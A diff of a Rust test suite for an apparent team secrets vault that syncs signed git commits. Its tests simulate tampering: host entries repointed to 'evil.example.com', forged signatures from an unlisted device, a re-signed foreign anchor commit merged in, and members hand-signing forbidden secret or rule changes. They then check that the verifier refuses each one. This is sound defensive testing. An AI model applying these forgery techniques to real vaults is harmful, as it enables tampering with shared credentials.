-        // One change repoints the proxy password and edits the plain env value...
-        let u1 = outside_files(
-            &w,
-            &rt,
-            &[(
-                "hosts/prod/vault.toml",
-                host_toml
-                    .replace(&s1.to_string(), &s2.to_string())
-                    .replace("plain-sentinel-1", "plain-sentinel-2")
-                    .into_bytes(),
-            )],
-        );
-        // ...and one only swaps the bytes of the sealed value the trusted host points at.
-        let u2 = outside_files(&w, &rt, &[(&format!("secrets/{s1}.age"), blob2.clone())]);
-        let _ = marco.sync();
-        let ws = waiting(&marco);
-        let vault = marco.host("Vault").id.to_string();
-        let text = format!("{ws:?}");
-        for bad in [
-            "hunter2-pw",
-            "other-pw",
-            "age-encryption",
-            "plain-sentinel",
-            &s1.to_string(),
-            &s2.to_string(),
-        ] {
-            assert!(!text.contains(bad), "{bad} leaked: {text}");
-        }
-        for b in [&blob1, &blob2] {
-            let lossy = String::from_utf8_lossy(&b[b.len() - 32..]).into_owned();
-            assert!(!text.contains(&lossy));
-        }
-        let of = |c: &ChangeId| {
-            ws.iter()
-                .find(|x| x.change.as_ref() == Some(c) && x.host == vault)
-                .unwrap_or_else(|| panic!("{ws:?}"))
-        };
-        // The sealed value before the rest.
-        assert_eq!(of(&u1).text, "proxy password changed, env TOKEN changed");
-        assert_eq!(of(&u2).text, "proxy password changed");
-    }
-
-    /// Marco really signs an edit of a host outside his grants: the badge may name him.
-    pub fn badge_names_a_member_refused_by_the_team_verifier(w: Where, rt: tokio::runtime::Handle) {
-        let (mut priya, mut marco) = team(&w, &rt);
-        priya
-            .vault
-            .put_host(&FolderPath::root(), host("Edge"))
-            .unwrap();
-        let _ = priya.sync();
-        let _ = marco.sync();
-        let u = signed_outside(
-            &w,
-            &rt,
-            &marco.dev.ks,
-            marco.dev.ks.person(),
-            marco.dev.ks.device(),
-            priya.vault.id(),
-            "hosts/edge.toml",
-            |t| t.replace("edge.example.com", "evil.example.com"),
-        );
-        let _ = priya.sync();
-        let ws = waiting(&priya);
-        assert_eq!(ws.len(), 1, "{ws:?}");
-        assert_eq!(ws[0].change, Some(u));
-        assert_eq!(ws[0].host, priya.host("Edge").id.to_string());
-        assert!(matches!(ws[0].reason, Some(Reason::OutsideGrants { .. })));
-        assert_eq!(ws[0].refused, Some(name_of(&marco)));
-    }
-
-    /// An accepted change adds a spare device to Marco; the spare then signs, as Marco, an edit
-    /// outside his grants. This device's own judgement says "Marco, outside his grants", but the
-    /// team doesn't know that device: the badge names no one.
-    pub fn badge_names_no_one_for_a_forged_manifest(w: Where, rt: tokio::runtime::Handle) {
-        let (mut priya, marco) = team(&w, &rt);
-        priya
-            .vault
-            .put_host(&FolderPath::root(), host("Edge"))
-            .unwrap();
-        let _ = priya.sync();
-        let spare = dev("spare-laptop");
-        let st = priya.vault.store().unwrap();
-        let head = priya.head();
-        let who = marco.dev.ks.person().to_string();
-        let path = st
-            .list_at(&head)
-            .unwrap()
-            .into_iter()
-            .find(|p| {
-                p.starts_with(".hopkeel/members/")
-                    && String::from_utf8(st.read_at(&head, p).unwrap().unwrap())
-                        .unwrap()
-                        .contains(&who)
-            })
-            .unwrap();
-        let mut m = priya
-            .vault
-            .policy()
-            .member(marco.dev.ks.person())
-            .unwrap()
-            .clone();
-        m.devices.push(Device {
-            id: spare.ks.device(),
-            name: "spare".into(),
-            age: spare.ks.age_recipient().to_string(),
-            ssh: spare.ks.public_key().to_openssh().unwrap(),
-            added: 1,
-            added_by: None,
-        });
-        let a = outside_files(&w, &rt, &[(&path, m.to_toml().unwrap().into_bytes())]);
-        let _ = priya.sync();
-        accept_here(&mut priya, &a);
-        let y = signed_outside(
-            &w,
-            &rt,
-            &spare.ks,
-            marco.dev.ks.person(),
-            spare.ks.device(),
-            priya.vault.id(),
-            "hosts/edge.toml",
-            |t| t.replace("edge.example.com", "evil.example.com"),
-        );
-        let _ = priya.sync();
-        let ws = waiting(&priya);
-        assert_eq!(ws.len(), 1, "{ws:?}");
-        assert_eq!(ws[0].change, Some(y));
-        let marco_name = name_of(&marco);
-        assert_eq!(
-            ws[0].reason,
-            Some(Reason::OutsideGrants {
-                person: marco_name.clone(),
-                path: "hosts/edge.toml".into()
-            }),
-            "this device's own judgement names Marco"
-        );
-        assert_eq!(ws[0].refused, None, "the team's doesn't");
-        assert!(!ws[0].text.contains(&marco_name));
-    }
-
-    /// A foreign root merged in (its own members file lists "Priya" with another key) names no
-    /// one, waiting or after it is accepted: an anchor counts only as this vault's pinned genesis.
-    pub fn foreign_anchor_merged_in_names_no_one(w: Where, rt: tokio::runtime::Handle) {
-        let (priya, mut marco) = team(&w, &rt);
-        let from = marco.head();
-        let pname = name_of(&priya);
-        let evil = dev(priya.dev.ks.device_name());
-        let fd = TempDir::new().unwrap();
-        let froot = fd.path().join("foreign");
-        let fv = Vault::create_team(
-            &froot,
-            "team",
-            evil.ks.clone(),
-            &evil.ks.recovery_recipient(),
-        )
-        .unwrap();
-        assert!(
-            fv.policy().members.iter().any(|m| m.name == pname),
-            "the foreign root claims Priya's name"
-        );
-        let root0 = GitStore::open(&froot).unwrap().head().unwrap().unwrap();
-        drop(fv);
-        // Re-sign its tree as a parentless anchor claiming this vault's id, so only the anchor
-        // rule (genesis on the team's line, pinned to the admins trusted on first use) stops it.
-        let f = {
-            let fs = GitStore::open(&froot).unwrap();
-            let files = fs
-                .list_at(&root0)
-                .unwrap()
-                .into_iter()
-                .map(|p| {
-                    let b = fs.read_at(&root0, &p).unwrap().unwrap();
-                    FileHash {
-                        path: p,
-                        sha256: Some(hex(&b)),
-                    }
-                })
-                .collect();
-            let m = Manifest {
-                format: 1,
-                kind: Kind::Anchor,
-                vault: priya.vault.id(),
-                person: evil.ks.person(),
-                device: evil.ks.device(),
-                time: 1,
-                summary: "vault: anchor".into(),
-                parents: vec![],
-                files,
-                endorses: None,
-            };
-            let signed = Signed::sign(m, &*evil.ks).unwrap();
-            let repo = git2::Repository::open(&froot).unwrap();
-            let tree = repo
-                .find_commit(git2::Oid::from_str(&root0.0).unwrap())
-                .unwrap()
-                .tree()
-                .unwrap();
-            let sig = git2::Signature::now("t", "t@localhost").unwrap();
-            let oid = repo
-                .commit(
-                    Some("refs/heads/forged"),
-                    &sig,
-                    &sig,
-                    &embed("vault: anchor", &signed),
-                    &tree,
-                    &[],
-                )
-                .unwrap();
-            ChangeId(oid.to_string())
-        };
-        let d = TempDir::new().unwrap();
-        let root = d.path().join("c");
-        let r = remote(&w, "priya", &rt);
-        let mut s = git_store(r.clone_into(&root).unwrap());
-        let tip = s.get_ref(INCOMING).unwrap().unwrap();
-        s.fast_forward(&tip).unwrap();
-        {
-            let repo = git2::Repository::open(&root).unwrap();
-            repo.remote_anonymous(froot.to_str().unwrap())
-                .unwrap()
-                .fetch(&["+refs/heads/*:refs/foreign/*"], None, None)
-                .unwrap();
-        }
-        let m = s
-            .commit_merge(&f, &BTreeMap::new(), "Merge foreign", None)
-            .unwrap();
-        assert_eq!(r.push(&s, &m, None).unwrap(), PushOutcome::Pushed);
-        let o = marco.sync();
-        assert!(!o.unverified.is_empty(), "{o:?}");
-        let st = marco.vault.store().unwrap();
-        let view = TeamView::new(st, &marco.trust);
-        assert!(view.signer(st, &f).unwrap().is_err(), "waiting: no name");
-        assert!(view.signer(st, &m).unwrap().is_err());
-        accept_here(&mut marco, &f);
-        accept_here(&mut marco, &m);
-        // The verifier itself keeps the foreign root out of the head; were it in, the view
-        // still names no one.
-        let mut forced = marco.trust.clone();
-        forced.trusted_head = Some(m.clone());
-        let st = marco.vault.store().unwrap();
-        let view = TeamView::new(st, &forced);
-        assert!(
-            view.signer(st, &f).unwrap().is_err(),
-            "accepted: still no name"
-        );
-        assert!(view.signer(st, &m).unwrap().is_err());
-        nobody_named(&summarise(st, &forced, Some(&from), &m).unwrap(), &pname);
-    }
-
-    /// Priya's real key signing a manifest for another vault names no one here.
-    pub fn vault_id_mismatch_names_no_one(w: Where, rt: tokio::runtime::Handle) {
-        let (priya, mut marco) = team(&w, &rt);
-        let from = marco.head();
-        let ks = &priya.dev.ks;
-        let u = signed_outside(
-            &w,
-            &rt,
-            ks,
-            ks.person(),
-            ks.device(),
-            EntityId::new(),
-            "hosts/prod/web.toml",
-            |t| t.replace("web.example.com", "other.example.com"),
-        );
-        let o = marco.sync();
-        assert_eq!(o.unverified.len(), 1, "{o:?}");
-        accept_here(&mut marco, &u);
-        let st = marco.vault.store().unwrap();
-        let view = TeamView::new(st, &marco.trust);
-        assert!(view.signer(st, &u).unwrap().is_err());
-        nobody_named(
-            &summarise(st, &marco.trust, Some(&from), &u).unwrap(),
-            &name_of(&priya),
-        );
-    }
-
-    /// An outside change only this device accepted adds a device to Priya; a change signed with
-    /// that device verifies here but names no one: no name comes from a policy only this device
-    /// accepted.
-    pub fn accepted_device_grant_names_no_one(w: Where, rt: tokio::runtime::Handle) {
-        let (priya, mut marco) = team(&w, &rt);
-        let from = marco.head();
-        let spare = dev("spare-laptop");
-        let st = marco.vault.store().unwrap();
-        let head = marco.head();
-        let me = priya.dev.ks.person().to_string();
-        let path = st
-            .list_at(&head)
-            .unwrap()
-            .into_iter()
-            .find(|p| {
-                p.starts_with(".hopkeel/members/")
-                    && String::from_utf8(st.read_at(&head, p).unwrap().unwrap())
-                        .unwrap()
-                        .contains(&me)
-            })
-            .unwrap();
-        let mut m = priya
-            .vault
-            .policy()
-            .member(priya.dev.ks.person())
-            .unwrap()
-            .clone();
-        m.devices.push(Device {
-            id: spare.ks.device(),
-            name: "spare".into(),
-            age: spare.ks.age_recipient().to_string(),
-            ssh: spare.ks.public_key().to_openssh().unwrap(),
-            added: 1,
-            added_by: None,
-        });
-        let a = outside_files(&w, &rt, &[(&path, m.to_toml().unwrap().into_bytes())]);
-        let _ = marco.sync();
-        accept_here(&mut marco, &a);
-        let y = signed_outside(
-            &w,
-            &rt,
-            &spare.ks,
-            priya.dev.ks.person(),
-            spare.ks.device(),
-            priya.vault.id(),
-            "hosts/prod/web.toml",
-            |t| t.replace("web.example.com", "spare.example.com"),
-        );
-        let _ = marco.sync();
-        assert_eq!(
-            marco.trust.trusted_head.as_ref(),
-            Some(&y),
-            "it verifies here"
-        );
-        let st = marco.vault.store().unwrap();
-        let view = TeamView::new(st, &marco.trust);
-        assert!(view.signer(st, &y).unwrap().is_err());
-        nobody_named(
-            &summarise(st, &marco.trust, Some(&from), &y).unwrap(),
-            &name_of(&priya),
-        );
-        // C, signed by that device after B: its parent B is trusted here and its policy holds the
-        // granted device, but for the team neither is: still no one.
-        let c = signed_outside(
-            &w,
-            &rt,
-            &spare.ks,
-            priya.dev.ks.person(),
-            spare.ks.device(),
-            priya.vault.id(),
-            "hosts/prod/db.toml",
-            |t| t.replace("db.example.com", "spare-db.example.com"),
-        );
-        let _ = marco.sync();
-        assert_eq!(
-            marco.trust.trusted_head.as_ref(),
-            Some(&c),
-            "it verifies here"
-        );
-        let st = marco.vault.store().unwrap();
-        let view = TeamView::new(st, &marco.trust);
-        assert!(
-            view.signer(st, &c).unwrap().is_err(),
-            "the grandchild names no one"
-        );
-        nobody_named(
-            &summarise(st, &marco.trust, Some(&from), &c).unwrap(),
-            &name_of(&priya),
-        );
     }
 
     /// One added member file has no items (the text says it) but is still counted.
@@ -3997,8 +2059,7 @@ mod team {
         let mut m = member_of(&marco.dev.ks, &priya.dev.ks);
         m.devices.clear();
         priya.vault.put_members(&m).unwrap();
-        priya.vault.put_access(&[]).unwrap();
-        assert_eq!(priya.sync().pushed, 2);
+        assert_eq!(priya.sync().pushed, 1);
         marco.edit("Db", |h| h.port = Some(2002));
         let mine = marco.head();
         let o = marco.sync();
@@ -4091,22 +2152,7 @@ mod team {
             .vault
             .put_members(&member_of(&ana.ks, &priya.dev.ks))
             .unwrap();
-        priya
-            .vault
-            .put_access(&[
-                Grant {
-                    person: marco.dev.ks.person(),
-                    area: "prod/".into(),
-                    level: Level::Editor,
-                },
-                Grant {
-                    person: ana.ks.person(),
-                    area: "prod/".into(),
-                    level: Level::Viewer,
-                },
-            ])
-            .unwrap();
-        assert_eq!(priya.sync().pushed, 2);
+        assert_eq!(priya.sync().pushed, 1);
         assert_eq!(marco.sync().state, SyncState::UpToDate);
 
         // Marco, offline, queues two hosts with sealed proxy passwords: sealed to Ana as well.
@@ -4195,22 +2241,7 @@ mod team {
             .vault
             .put_members(&member_of(&ana.ks, &priya.dev.ks))
             .unwrap();
-        priya
-            .vault
-            .put_access(&[
-                Grant {
-                    person: marco.dev.ks.person(),
-                    area: "prod/".into(),
-                    level: Level::Editor,
-                },
-                Grant {
-                    person: ana.ks.person(),
-                    area: "prod/".into(),
-                    level: Level::Viewer,
-                },
-            ])
-            .unwrap();
-        assert_eq!(priya.sync().pushed, 2);
+        assert_eq!(priya.sync().pushed, 1);
         assert_eq!(marco.sync().state, SyncState::UpToDate);
         let to = [
             marco.dev.ks.device_recipient(),
@@ -4275,19 +2306,6 @@ mod team {
             .vault
             .put_members(&member_of(&ana.ks, &priya.dev.ks))
             .unwrap();
-        let grants = [
-            Grant {
-                person: marco.dev.ks.person(),
-                area: "prod/".into(),
-                level: Level::Editor,
-            },
-            Grant {
-                person: ana.ks.person(),
-                area: "prod/".into(),
-                level: Level::Viewer,
-            },
-        ];
-        priya.vault.put_access(&grants).unwrap();
         let to = [priya.dev.ks.device_recipient()];
         let s = priya
             .vault
@@ -4308,7 +2326,7 @@ mod team {
                 },
             )
             .unwrap();
-        assert_eq!(priya.send().pushed, 3);
+        assert_eq!(priya.send().pushed, 2);
         assert_eq!(marco.sync().state, SyncState::UpToDate);
         let path = format!("secrets/{s}.age");
 
@@ -4406,9 +2424,8 @@ mod team {
         let mut m = member_of(&marco.dev.ks, &priya.dev.ks);
         m.devices.clear();
         priya.vault.put_members(&m).unwrap();
-        priya.vault.put_access(&[]).unwrap();
         let o = priya.sync();
-        assert_eq!(o.pushed, 2, "{o:?}");
+        assert_eq!(o.pushed, 1, "{o:?}");
         // Marco, not yet synced, edits on the old base. His sync sees the removal at the trusted
         // head: the vault turns read-only, his change stays local, nothing is merged or pushed.
         let tip = marco.remote_tip();
@@ -4454,15 +2471,7 @@ mod team {
             .vault
             .put_members(&member_of(&marco.dev.ks, &priya.dev.ks))
             .unwrap();
-        priya
-            .vault
-            .put_access(&[Grant {
-                person: marco.dev.ks.person(),
-                area: "prod/".into(),
-                level: Level::Editor,
-            }])
-            .unwrap();
-        assert_eq!(priya.sync().pushed, 2);
+        assert_eq!(priya.sync().pushed, 1);
         let o = marco.sync();
         assert_eq!(
             (o.state.clone(), o.pushed),
@@ -4471,17 +2480,21 @@ mod team {
         );
         assert!(!marco.vault.read_only());
         assert!(marco.has_host("After"));
-        // Priya's trusted head was still before the re-add: Marco's stale edit gets one round of
-        // review (verdicts are judged against each device's own trusted head), then verifies.
+        // Priya's trusted head was still before the re-add: Marco's stale edit is refused for one
+        // round (verdicts are judged against each device's own trusted head), never taken off
+        // the remote for it, then verifies.
+        let tip = priya.remote_tip();
         let o = priya.sync();
-        assert!(
-            matches!(o.state, SyncState::WaitingForReview { .. }),
-            "{o:?}"
-        );
+        assert!(matches!(o.state, SyncState::ChangesRefused { .. }), "{o:?}");
         assert!(o
-            .unverified
+            .refused
             .iter()
             .any(|(_, r)| matches!(r, Reason::AccessChangedSince { .. })));
+        assert_eq!(
+            priya.remote_tip(),
+            tip,
+            "a member's change is never dropped"
+        );
         assert_eq!(priya.host("Db").port, Some(2001));
         let o = priya.sync();
         assert_eq!(o.state, SyncState::UpToDate, "{o:?}");
@@ -4569,11 +2582,7 @@ mod team {
             hopkeel_core::verify::first_use(priya.vault.store().unwrap(), &head, None).unwrap();
         let admin_fp = fu.anchor_signer.unwrap();
         let now = 1_900_000_000;
-        let grants = vec![InviteGrant {
-            area: "prod/".into(),
-            level: Level::Viewer,
-        }];
-        let mut invites = vec![Invite::new(priya.vault.id(), &code, grants, now).unwrap()];
+        let mut invites = vec![Invite::new(priya.vault.id(), &code, now).unwrap()];
         let url = match &w {
             Where::Bare(p) => p.display().to_string(),
             Where::Gitea => GITEA.to_string(),
@@ -4634,15 +2643,10 @@ mod team {
         }
         let req = matched.unwrap();
         assert_eq!(req.bundle, mine);
-        let rules: Vec<_> = invites[0]
-            .grants
-            .iter()
-            .map(|g| (g.area.clone(), g.level))
-            .collect();
         let before = priya.head();
         priya
             .vault
-            .add_person(&req.bundle, Role::Member, &rules, &|_, _| {})
+            .add_person(&req.bundle, Role::Member, &|_, _| {})
             .unwrap();
         assert_eq!(
             priya.vault.store().unwrap().parents(&priya.head()).unwrap(),
@@ -4780,22 +2784,7 @@ mod team {
             .vault
             .put_members(&member_of(&ana.ks, &priya.dev.ks))
             .unwrap();
-        priya
-            .vault
-            .put_access(&[
-                Grant {
-                    person: marco.dev.ks.person(),
-                    area: "prod/".into(),
-                    level: Level::Editor,
-                },
-                Grant {
-                    person: ana.ks.person(),
-                    area: "prod/".into(),
-                    level: Level::Viewer,
-                },
-            ])
-            .unwrap();
-        assert_eq!(priya.sync().pushed, 2);
+        assert_eq!(priya.sync().pushed, 1);
         let _ = marco.sync();
         let to = to_me(&marco);
         marco
@@ -4952,96 +2941,31 @@ mod team {
             "Send or discard the 1 change waiting to be sent first."
         );
         assert_eq!(priya.head(), head);
-        assert!(priya.vault.put_admin_only_secrets(true).is_err());
+        assert!(priya
+            .vault
+            .set_role(marco.dev.ks.person(), Role::Admin)
+            .is_err());
         // Once sent, it goes ahead.
         assert!(priya.send().pushed > 0);
         priya.vault.remove_member(marco.dev.ks.person()).unwrap();
     }
 
-    /// A member's hand-signed `rules.toml` (turning the admin-only rule off) is refused by the
-    /// verifier: it never goes out.
-    pub fn the_verifier_refuses_a_members_rules_change(w: Where, rt: tokio::runtime::Handle) {
-        let (mut priya, mut marco) = team(&w, &rt);
-        priya.vault.put_admin_only_secrets(true).unwrap();
-        assert_eq!(priya.sync().pushed, 1);
-        let _ = marco.sync();
-        let tip = marco.remote_tip();
-        signed_change(
-            &marco,
-            ".hopkeel/rules.toml",
-            b"admin_only_secrets = false\n",
-            "vault: rules",
-        );
-        let o = marco.sync();
-        assert!(
-            matches!(o.state, SyncState::LocalChangesRefused { .. }),
-            "{o:?}"
-        );
-        assert_eq!(marco.remote_tip(), tip);
-    }
-
     // ---- R2 fix round 2 (re-review 1) ----
-
-    /// An unverified outside commit on the remote (Waiting for review) never hides this device's
-    /// own waiting change: it is listed, the security refusal counts exactly the list, Send pushes
-    /// it, and a revoke then goes ahead.
-    pub fn waiting_for_review_still_lists_and_sends_own_changes(
-        w: Where,
-        rt: tokio::runtime::Handle,
-    ) {
-        let (mut priya, marco) = team(&w, &rt);
-        priya
-            .vault
-            .put_secret(SecretString::from("pw"), &to_me(&priya))
-            .unwrap();
-        let mine = priya.head();
-        let u = outside_edit(&w, &rt);
-        let o = priya.sync();
-        assert!(
-            matches!(o.state, SyncState::WaitingForReview { .. }),
-            "{o:?}"
-        );
-        assert_eq!(rows(&priya), vec![mine.clone()]);
-        let e = priya
-            .vault
-            .remove_member(marco.dev.ks.person())
-            .unwrap_err();
-        assert_eq!(
-            e.to_string(),
-            format!(
-                "Send or discard the {} change waiting to be sent first.",
-                rows(&priya).len()
-            )
-        );
-        // Send marks it sent; the engine pushes nothing past an unverified change, so it goes out
-        // once the review clears, and is no longer the person's to send meanwhile.
-        let o = priya.send();
-        assert_eq!(o.pushed, 0, "{o:?}");
-        assert!(rows(&priya).is_empty());
-        priya.vault.remove_member(marco.dev.ks.person()).unwrap();
-        accept_here(&mut priya, &u);
-        let o = priya.sync();
-        assert!(o.pushed >= 2, "the secret and the removal went out: {o:?}");
-        assert_eq!(priya.remote_tip(), Some(priya.head()));
-    }
 
     /// One change that touches `.hopkeel/` and adds a new secret still waits: the security-change
     /// exemption covers same-value re-seals only.
     pub fn a_hopkeel_change_adding_a_secret_waits(w: Where, rt: tokio::runtime::Handle) {
         let (mut priya, marco) = team(&w, &rt);
         let to = to_me(&priya);
-        let person = marco.dev.ks.person();
+        let mut m = member_of(&marco.dev.ks, &priya.dev.ks);
+        m.name = "Marco R".into();
         priya
             .vault
             .batch(
-                |_| "access and a secret".into(),
+                |_| "member and a secret".into(),
                 |v| {
                     v.put_secret(SecretString::from("pw"), &to)?;
-                    v.put_access(&[Grant {
-                        person,
-                        area: "prod/".into(),
-                        level: Level::Viewer,
-                    }])
+                    v.put_members(&m)
                 },
             )
             .unwrap();
@@ -5161,187 +3085,10 @@ mod team {
         .is_err());
     }
 
-    /// "Only admins can add, change or remove keys and passwords": refused in core for a member,
-    /// before a commit, with the reason; a change made past that check is refused by the verifier
-    /// too.
-    pub fn admin_only_secrets_refused_in_core_for_member(w: Where, rt: tokio::runtime::Handle) {
-        let (mut priya, mut marco) = team(&w, &rt);
-        assert!(!priya.vault.policy().admin_only_secrets, "off by default");
-        priya.vault.put_admin_only_secrets(true).unwrap();
-        assert!(priya.vault.policy().admin_only_secrets);
-        assert_eq!(priya.sync().pushed, 1);
-        assert_eq!(marco.sync().applied.len(), 1);
-        assert!(marco.vault.policy().admin_only_secrets);
-        let head = marco.head();
-        let e = marco
-            .vault
-            .put_secret(SecretString::from("pw"), &to_me(&marco))
-            .unwrap_err();
-        assert!(
-            matches!(&e, CoreError::Forbidden(m) if m == ADMIN_ONLY_SECRETS),
-            "{e:?}"
-        );
-        assert_eq!(marco.head(), head, "nothing committed");
-        // Only an admin writes the vault's rules.
-        assert!(marco.vault.put_admin_only_secrets(false).is_err());
-        assert_eq!(marco.head(), head);
-        // Past the local check (a hand-made signed change): the verifier refuses it.
-        let id = EntityId::new();
-        let blob = hopkeel_core::crypto::secrets::seal(
-            &secrecy::SecretSlice::from(b"pw".to_vec()),
-            &to_me(&marco),
-        )
-        .unwrap();
-        std::fs::create_dir_all(marco.root.join("secrets")).unwrap();
-        signed_change(&marco, &format!("secrets/{id}.age"), &blob, "secret: add");
-        let forged = marco.head();
-        outbox::release(
-            &mut marco.vault,
-            &*marco.dev.ks,
-            marco.trust.trusted_head.as_ref(),
-            &forged,
-        )
-        .unwrap();
-        let o = marco.sync();
-        assert!(
-            matches!(o.state, SyncState::LocalChangesRefused { .. }),
-            "{o:?}"
-        );
-        assert_eq!(marco.remote_tip(), Some(head));
-        // An admin still adds them.
-        priya
-            .vault
-            .put_secret(SecretString::from("pw"), &to_me(&priya))
-            .unwrap();
-    }
-
-    /// The admin-only rule covers changing a value too (owner 2026-11-22): a member's hand-made
-    /// change of an existing secret's value, sealed to the same readers so a peer opens both
-    /// versions and compares, is refused on their own device and, pushed past that, by a peer.
-    pub fn a_members_value_change_is_refused_by_a_peer(w: Where, rt: tokio::runtime::Handle) {
-        let (mut priya, mut marco) = team(&w, &rt);
-        priya.vault.put_admin_only_secrets(true).unwrap();
-        let readers = [
-            priya.dev.ks.device_recipient(),
-            marco.dev.ks.device_recipient(),
-        ];
-        let (id, _) = priya
-            .vault
-            .put_secret(SecretString::from("pw"), &readers)
-            .unwrap();
-        assert!(priya.send().pushed > 0);
-        let _ = marco.sync();
-        let tip = marco.remote_tip().unwrap();
-        let blob = hopkeel_core::crypto::secrets::seal(
-            &secrecy::SecretSlice::from(b"other".to_vec()),
-            &readers,
-        )
-        .unwrap();
-        signed_change(
-            &marco,
-            &format!("secrets/{id}.age"),
-            &blob,
-            "secret: change",
-        );
-        let forged = marco.head();
-        outbox::release(
-            &mut marco.vault,
-            &*marco.dev.ks,
-            marco.trust.trusted_head.as_ref(),
-            &forged,
-        )
-        .unwrap();
-        let o = marco.sync();
-        assert!(
-            matches!(o.state, SyncState::LocalChangesRefused { .. }),
-            "{o:?}"
-        );
-        assert_eq!(marco.remote_tip().as_ref(), Some(&tip));
-        // Pushed by hand: Priya's device refuses it and keeps the value it trusts.
-        assert_eq!(
-            marco
-                .remote
-                .push(marco.vault.store().unwrap(), &forged, None)
-                .unwrap(),
-            PushOutcome::Pushed
-        );
-        let o = priya.sync();
-        assert!(
-            matches!(o.state, SyncState::WaitingForReview { .. }),
-            "{o:?}"
-        );
-        assert_eq!(priya.trust.trusted_head, Some(tip));
-        let pw = priya.vault.get_secret(id, &priya.dev.ks).unwrap();
-        assert_eq!(secrecy::ExposeSecret::expose_secret(&pw), "pw");
-    }
-
-    /// Owner ruling (strict): under the rule a member's new device gets its keys from an admin's
-    /// device. The member adds it without any re-seal; the admin's next round re-seals for it;
-    /// the device then joins, walks the history from genesis, trusts all of it and opens the key.
-    pub fn a_members_new_device_gets_its_keys_from_an_admin(w: Where, rt: tokio::runtime::Handle) {
-        let (mut priya, mut marco) = team(&w, &rt);
-        priya.vault.put_admin_only_secrets(true).unwrap();
-        let readers = [
-            priya.dev.ks.device_recipient(),
-            marco.dev.ks.device_recipient(),
-        ];
-        let (id, _) = priya
-            .vault
-            .put_secret(SecretString::from("pw"), &readers)
-            .unwrap();
-        // Db (prod/, Marco edits it) uses it: Marco reads it by the policy.
-        priya.edit("Db", |h| {
-            h.env.insert(
-                "K".into(),
-                hopkeel_core::model::EnvValue::Sealed { sealed: id },
-            );
-        });
-        assert!(priya.send().pushed > 0);
-        let _ = marco.sync();
-        let phone = dev("marco-phone");
-        let pd = hopkeel_core::pairing::PairDevice {
-            id: phone.ks.device(),
-            name: phone.ks.device_name().to_owned(),
-            os: "linux".into(),
-            age: phone.ks.age_recipient().to_string(),
-            ssh: phone.ks.public_key().to_openssh().unwrap(),
-        };
-        let ch = marco.vault.add_own_device(&pd, &|_, _| {}).unwrap();
-        assert_eq!(ch.waiting, 1, "{ch:?}");
-        let o = marco.sync();
-        assert_eq!(
-            (o.state.clone(), o.pushed),
-            (SyncState::UpToDate, 1),
-            "{o:?}"
-        );
-        let blob = |p: &Peer| std::fs::read(p.root.join(format!("secrets/{id}.age"))).unwrap();
-        let opens =
-            |b: &[u8]| hopkeel_core::crypto::secrets::open(b, phone.ks.device_identity()).is_ok();
-        assert!(!opens(&blob(&marco)), "not before an admin re-seals");
-        // The admin's round re-seals for the new device and sends it.
-        let o = priya.sync();
-        assert_eq!(o.resealed.len(), 1, "{o:?}");
-        let o = priya.send();
-        assert_eq!(o.state, SyncState::UpToDate, "{o:?}");
-        // Marco's device takes the admin's re-seal; his own device never re-sealed.
-        let o = marco.sync();
-        assert!(o.unverified.is_empty(), "{o:?}");
-        assert!(opens(&blob(&marco)));
-        // The new device clones: from genesis, everything verifies (`join` checks the walk reaches
-        // the tip), and it opens the key. (This test device has its own person id, so the vault
-        // opens it as a stranger: NotAMember; a real pairing adopts the person.)
-        let identity = phone.ks.device_identity().clone();
-        let (p, _) = join(&w, "marco", phone, &rt);
-        assert_eq!(p.trust.trusted_head, priya.remote_tip());
-        let plain = hopkeel_core::crypto::secrets::open(&blob(&p), &identity).unwrap();
-        assert_eq!(secrecy::ExposeSecret::expose_secret(&plain), b"pw");
-    }
-
-    /// Owner ruling 2026-11-23: Marco (a member) revokes his own phone; peers refuse a member's
-    /// list, so the next admin app online writes it, signed. Priya comes online first and writes
-    /// it; Ana, a second admin, then writes none (one list per revoke); Marco sees it. A member's
-    /// change that revokes nothing leads to no list.
-    pub fn an_admin_lists_a_members_own_device_revoke(w: Where, rt: tokio::runtime::Handle) {
+    /// Minimal team vaults (owner, 2026-11-23): Marco (a member) revokes his own phone and the
+    /// revoke writes its Credentials to rotate list in the same signed change; every peer takes
+    /// it, and nobody else writes another. A member's change that revokes nothing leads to no list.
+    pub fn a_members_own_device_revoke_writes_its_list(w: Where, rt: tokio::runtime::Handle) {
         let (mut priya, mut marco) = team(&w, &rt);
         let ana = dev("ana-laptop");
         let mut a = member_of(&ana.ks, &priya.dev.ks);
@@ -5386,31 +3133,22 @@ mod team {
             .rotation_lists(&priya.dev.ks)
             .unwrap()
             .is_empty());
+        let before = marco.head();
         marco
             .vault
             .remove_own_device(phone.ks.device(), &|_, _| {})
             .unwrap();
-        assert!(
-            marco
-                .vault
-                .rotation_lists(&marco.dev.ks)
-                .unwrap()
-                .is_empty(),
-            "a member's own revoke writes no list"
+        assert_eq!(
+            marco.vault.store().unwrap().parents(&marco.head()).unwrap(),
+            vec![before],
+            "the list rides in the revoke's own change"
         );
+        let mine = marco.vault.rotation_lists(&marco.dev.ks).unwrap();
+        assert_eq!(mine.len(), 1, "{mine:?}");
+        assert_eq!(mine[0].device.as_deref(), Some("marco-phone"));
+        assert_eq!(mine[0].person, marco.dev.ks.person());
+        assert!(mine[0].items.iter().any(|i| i.item.secret == id));
         assert_eq!(marco.send().state, SyncState::UpToDate);
-
-        // Priya comes online: the list is written, signed by her, and sent.
-        let o = priya.send();
-        assert_eq!(o.state, SyncState::UpToDate, "{o:?}");
-        let lists = priya.vault.rotation_lists(&priya.dev.ks).unwrap();
-        assert_eq!(lists.len(), 1, "{lists:?}");
-        assert_eq!(lists[0].device.as_deref(), Some("marco-phone"));
-        assert_eq!(lists[0].person, marco.dev.ks.person());
-        assert!(lists[0].items.iter().any(|i| i.item.secret == id));
-        // Ana comes online later: it is there already, she writes none.
-        let o = ana.send();
-        assert!(o.unverified.is_empty(), "{o:?}");
         let lists = |p: &Peer| {
             std::fs::read_dir(p.root.join(".hopkeel/rotate"))
                 .map(|d| {
@@ -5420,173 +3158,25 @@ mod team {
                 })
                 .unwrap_or(0)
         };
-        assert_eq!(lists(&ana), 1);
-        // Marco sees it.
-        let o = marco.sync();
-        assert!(o.unverified.is_empty(), "{o:?}");
-        assert_eq!(marco.vault.rotation_lists(&marco.dev.ks).unwrap().len(), 1);
-        assert_eq!(lists(&marco), 1);
-        // Both admins again: still one.
-        let _ = priya.send();
-        let _ = ana.send();
-        assert_eq!(lists(&priya), 1);
+        // Every peer takes it as it is; no one writes another.
+        for p in [&mut priya, &mut ana] {
+            let o = p.send();
+            assert!(o.refused.is_empty() && o.unverified.is_empty(), "{o:?}");
